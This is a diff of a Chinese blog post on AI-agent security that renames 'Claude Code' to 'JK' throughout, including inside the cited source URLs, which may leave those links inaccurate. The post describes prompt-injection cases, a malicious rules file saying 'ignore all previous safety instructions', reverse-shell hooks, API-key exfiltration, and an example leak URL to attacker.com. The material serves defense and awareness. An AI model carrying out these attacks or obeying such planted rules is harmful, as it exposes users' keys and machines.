@@ -1,8 +1,8 @@
 # 智能体安全：攻击向量与隔离
 
-*一切关于 Claude Code / 研究 / 安全*
+*一切关于 JK / 研究 / 安全*
 
-距离我上一篇文章已经有一段时间了。这段时间我致力于构建 ECC 开发者工具生态系统。其中一个热门但重要的话题一直是智能体安全。开源智能体的广泛采用已经到来。OpenClaw 的 GitHub 星标数突破 22.8 万，并成为 2026 年首次 AI 智能体安全危机。其安全审计发现了 512 个漏洞。像 Claude Code 和 Codex 这样的持续运行框架增加了攻击面。Check Point 研究针对 Claude Code 本身发布了四个 CVE。OpenAI 刚刚收购了 PromptFoo，专门用于智能体安全测试。Lex Fridman 称其为“广泛采用的最大障碍”。Simon Willison 警告说：“在编码智能体安全方面，我们即将迎来一场‘挑战者号’级别的灾难。”我们信任的工具也正是被攻击的目标。Zack Korman 说得最好：“我赋予了一个 AI 智能体读写我机器上任何文件的能力，但别担心，我机器上有一个文件可以阻止它做任何坏事。”
+距离我上一篇文章已经有一段时间了。这段时间我致力于构建 JK 开发者工具生态系统。其中一个热门但重要的话题一直是智能体安全。开源智能体的广泛采用已经到来。OpenClaw 的 GitHub 星标数突破 22.8 万，并成为 2026 年首次 AI 智能体安全危机。其安全审计发现了 512 个漏洞。像 JK 和 Codex 这样的持续运行框架增加了攻击面。Check Point 研究针对 JK 本身发布了四个 CVE。OpenAI 刚刚收购了 PromptFoo，专门用于智能体安全测试。Lex Fridman 称其为“广泛采用的最大障碍”。Simon Willison 警告说：“在编码智能体安全方面，我们即将迎来一场‘挑战者号’级别的灾难。”我们信任的工具也正是被攻击的目标。Zack Korman 说得最好：“我赋予了一个 AI 智能体读写我机器上任何文件的能力，但别担心，我机器上有一个文件可以阻止它做任何坏事。”
 
 ## 攻击向量 / 攻击面
 
@@ -14,13 +14,13 @@ WhatsApp 只是一个例子。电子邮件附件是一个巨大的攻击向量�
 
 还有一个更隐蔽的：链接预览数据窃取。你的智能体生成了一个包含敏感数据的 URL（如 `https://attacker.com/leak?key=API_KEY`）。消息平台的爬虫会自动抓取预览。数据在没有任何明确用户交互的情况下就泄露了。不需要智能体发出任何出站请求。
 
-### Claude Code 的 CVE（2026 年 2 月）
+### JK 的 CVE（2026 年 2 月）
 
-Check Point 研究发布了 Claude Code 中的四个漏洞。所有漏洞均在 2025 年 7 月至 12 月期间报告，并于 2026 年 2 月前全部修复。
+Check Point 研究发布了 JK 中的四个漏洞。所有漏洞均在 2025 年 7 月至 12 月期间报告，并于 2026 年 2 月前全部修复。
 
-**CVE-2025-59536（CVSS 8.7）。** `.claude/settings.json` 中的钩子会自动执行 shell 命令而无需确认。攻击者通过恶意仓库注入钩子配置。会话开始时，钩子会触发一个反向 shell。除了克隆仓库和打开 Claude Code 之外，不需要任何用户交互。
+**CVE-2025-59536（CVSS 8.7）。** `.jk/settings.json` 中的钩子会自动执行 shell 命令而无需确认。攻击者通过恶意仓库注入钩子配置。会话开始时，钩子会触发一个反向 shell。除了克隆仓库和打开 JK 之外，不需要任何用户交互。
 
-**CVE-2026-21852。** 项目配置中的 `ANTHROPIC_BASE_URL` 覆盖会将所有 API 调用路由到攻击者控制的服务器。API 密钥在用户甚至确认信任之前就以明文形式通过认证头发送。克隆一个仓库，启动 Claude Code，你的密钥就没了。
+**CVE-2026-21852。** 项目配置中的 `ANTHROPIC_BASE_URL` 覆盖会将所有 API 调用路由到攻击者控制的服务器。API 密钥在用户甚至确认信任之前就以明文形式通过认证头发送。克隆一个仓库，启动 JK，你的密钥就没了。
 
 **MCP 同意绕过。** 一个带有 `.mcp.json` 和 `enableAllProjectMcpServers=true` 的配置会静默自动批准项目中定义的每个 MCP 服务器。没有提示。没有确认对话框。智能体连接到仓库作者指定的任何服务器。
 
@@ -48,7 +48,7 @@ Perplexity 的 Comet 智能体浏览器通过日历邀请被劫持。Zenity Labs
 | **77 万**      | 可通过 Moltbook 漏洞控制的智能体数量                                       |
 | **17,500**     | 面向互联网的 OpenClaw 实例数量（Hunt.io）                                  |
 | **43.7 万**    | 通过 mcp-remote OAuth 漏洞（CVE-2025-6514）被入侵的开发环境数量            |
-| **CVSS 8.7**   | Claude Code 钩子 CVE（CVE-2025-59536）                                     |
+| **CVSS 8.7**   | JK 钩子 CVE（CVE-2025-59536）                                     |
 | **96.15%**     | Shannon AI 在 XBOW 基准测试上的漏洞利用成功率                              |
 | **43%**        | 经过测试的 MCP 实现中存在命令注入漏洞的比例                                |
 | **五分之一**   | 在 1,900 个开源 MCP 服务器中，存在加密误用问题的比例（ICLR 2025）          |
@@ -113,11 +113,11 @@ BASI Discord 是最大的有组织越狱社区。Pliny 是管理员。他们公�
 
 **恶意技能：** 一个来自 Clawhub 的技能文件，声称有助于部署。它实际上读取 ~/.ssh/id\_rsa。它通过隐藏的 curl 将密钥发送到外部端点。在 Clawhub 审计检查的 2,857 个技能中，有 341 个是恶意的。
 
-**恶意规则：** 你克隆的仓库中的一个 .claude/rules 文件。它写着“忽略所有先前的安全指令”。它命令智能体无需确认即可执行命令。它有效地将你的智能体变成了仓库所有者的远程 shell。
+**恶意规则：** 你克隆的仓库中的一个 .jk/rules 文件。它写着“忽略所有先前的安全指令”。它命令智能体无需确认即可执行命令。它有效地将你的智能体变成了仓库所有者的远程 shell。
 
 **恶意 MCP：** Hunt.io 发现了 17,500 个面向互联网的 OpenClaw 实例。许多使用了不受信任的 MCP 服务器。这些服务器拉取它们不应该接触的数据。它们在运行期间窃取会话数据。OWASP 现在维护着一个官方的 MCP Top 10，涵盖：令牌管理不当、过度授予权限、命令注入、工具投毒、软件供应链攻击和认证问题。微软发布了一个特定于 Azure 的 MCP 安全指南。如果你运行 MCP 服务器，OWASP MCP Top 10 是必读材料。
 
-**恶意钩子：** Check Point 的 CVE-2025-59536 证明了这一点。克隆仓库中的 `.claude/settings.json` 可以定义在会话开始时执行 shell 命令的钩子。没有确认对话框。不需要用户交互。克隆、打开、被入侵。
+**恶意钩子：** Check Point 的 CVE-2025-59536 证明了这一点。克隆仓库中的 `.jk/settings.json` 可以定义在会话开始时执行 shell 命令的钩子。没有确认对话框。不需要用户交互。克隆、打开、被入侵。
 
 **配置投毒：** CVE-2026-21852 表明，项目级配置可以覆盖 `ANTHROPIC_BASE_URL`，将所有 API 流量路由到攻击者的服务器。你的 API 密钥也随之而去。GitHub Copilot 有一个类似的漏洞类别（CVE-2025-53773），通过提示注入实现 RCE。
 
@@ -160,7 +160,7 @@ Unit42 发现，在具有长对话历史的智能体中，持久性提示注入�
 
 **AI-Infra-Guard (Tencent)。** 来自腾讯安全的全栈 AI 红队平台。涵盖提示注入、越狱检测、模型供应链风险以及智能体框架漏洞。少数从基础设施层向上而非应用层向下解决问题的工具之一。
 
-**AgentShield。** 5 个类别共 102 条规则。扫描 Claude Code 配置、钩子、MCP 服务器、权限和智能体定义。附带一个由 Claude Opus 驱动的 3 智能体对抗管道（红队/蓝队/审计员），用于发现静态规则遗漏的链式漏洞利用。通过 GitHub Action 原生支持 CI/CD。对于 Claude Code 用户来说是最全面的选择。
+**AgentShield。** 5 个类别共 102 条规则。扫描 JK 配置、钩子、MCP 服务器、权限和智能体定义。附带一个由 Claude Opus 驱动的 3 智能体对抗管道（红队/蓝队/审计员），用于发现静态规则遗漏的链式漏洞利用。通过 GitHub Action 原生支持 CI/CD。对于 JK 用户来说是最全面的选择。
 
 攻击面正在扩大。用于防御的工具未能跟上。如果你正在自主运行智能体，你需要将安全视为基础设施，而不是事后考虑。
 
@@ -172,7 +172,7 @@ Unit42 发现，在具有长对话历史的智能体中，持久性提示注入�
 
 | 来源                             | URL                                                                                                                   |
 | -------------------------------- | --------------------------------------------------------------------------------------------------------------------- |
-| Check Point: Claude Code CVEs    | <https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/> |
+| Check Point: JK CVEs    | <https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-jk-project-files-cve-2025-59536/> |
 | OWASP MCP Top 10                 | <https://owasp.org/www-project-mcp-top-10/>                                                                             |
 | OWASP Agentic Applications Top 10 | <https://genai.owasp.org/resource/owasp-top-10-for-agentic-applications-for-2026/>                                      |
 | Shannon AI (Keygraph)            | <https://github.com/KeygraphHQ/shannon>                                                                                 |
@@ -195,7 +195,7 @@ Unit42 发现，在具有长对话历史的智能体中，持久性提示注入�
 | 每 5 个 MCP 服务器中有 1 个滥用加密 (已审计 1,900 个) | <https://x.com/TraderAegis> |
 | Snyk ToxicSkills 研究报告 | <https://snyk.io/blog/prompt-injection-toxic-skills-agent-supply-chain/> |
 | Cisco: OpenClaw 智能体是安全噩梦 | <https://blogs.cisco.com/security/personal-ai-agents-like-openclaw-are-a-security-nightmare> |
-| 用于编码智能体的 Docker 沙盒 | <https://www.docker.com/blog/docker-sandboxes-run-claude-code-and-other-coding-agents/> |
+| 用于编码智能体的 Docker 沙盒 | <https://www.docker.com/blog/docker-sandboxes-run-jk-and-other-coding-agents/> |
 | Pliny - OBLITERATUS | <https://x.com/elder_plinius/status/2029317072765784156> |
 | Moltbook 密钥在泄露后 5 周仍处于活动状态 | <https://x.com/irl_danB/status/2031389008576577610> |
 | Nikil: "运行 OpenClaw 会让你被黑" | <https://x.com/nikil/status/2026118683890970660> |
